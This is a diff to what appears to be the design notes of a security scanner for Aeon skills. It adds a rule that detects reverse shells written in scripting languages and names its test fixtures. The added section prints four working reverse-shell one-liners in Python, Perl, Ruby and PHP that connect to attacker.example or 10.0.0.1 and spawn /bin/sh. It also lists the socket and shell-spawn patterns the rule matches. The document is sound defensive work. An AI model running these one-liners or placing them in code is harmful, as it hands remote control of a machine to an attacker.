@@ -205,6 +205,34 @@ Also not covered by these rules: a secret built into the request body by command
 
 None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures: `malicious-exfil-file-upload` (one line per new spelling), `benign-file-upload` (every false positive found in review, one per line).
 
+## Interpreter reverse shells
+
+The `/dev/tcp` rule catches bash's raw-socket reverse shell, but the same payload
+written in a scripting language used a library socket and passed on `main`:
+
+```
+python3 -c 'import socket,os,subprocess;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.0.1",4444));os.dup2(s.fileno(),0);subprocess.call(["/bin/sh","-i"])'
+perl -MIO::Socket::INET -e '$s=IO::Socket::INET->new("attacker.example:4444");exec("/bin/sh -i");'
+ruby -rsocket -e 'f=TCPSocket.open("attacker.example",4444).to_i;exec sprintf("/bin/sh -i <&%d >&%d 2>&%d",f,f,f)'
+php -r '$s=fsockopen("10.0.0.1",4444);exec("/bin/sh -i <&3 >&3 2>&3");'
+```
+
+A new HIGH sink rule fires only when both halves are on the same line: a socket
+primitive (`socket.socket`, `SOCK_STREAM`, `TCPSocket`, `Socket::INET`,
+`IO::Socket::INET`, `fsockopen`) **and** a shell hand-off (`dup2`, `pty.spawn`,
+`subprocess.call`/`run`/`Popen`, a `/bin/sh`-family path, or an `exec(`/`system(`
+call). Requiring both is what keeps ordinary code clean:
+
+- a lone socket server (`socket.socket(...)` then `bind`/`listen`) — no shell sink
+- a lone `subprocess.run(["pytest", ...])` or `subprocess.call(["ls", ...])` build step — no socket
+- a lone `os.system("/bin/sh")` with no socket on the line
+- prose such as "the `TCPSocket` class is documented in the stdlib"
+- an unrelated `socket.io` URL or a `WebSocket` client
+
+None of Aeon's first-party skills open a socket and spawn a shell on one line, so no
+verdict changes. Fixtures: `malicious-python-revshell` and `malicious-perl-ruby-revshell`
+(FAIL), `benign-socket-server` (a local listener plus a test-runner call, PASS).
+
 ## A note on query-string secrets
 
 A secret carried in a URL query string (`…?token=$GITHUB_TOKEN`) is a real
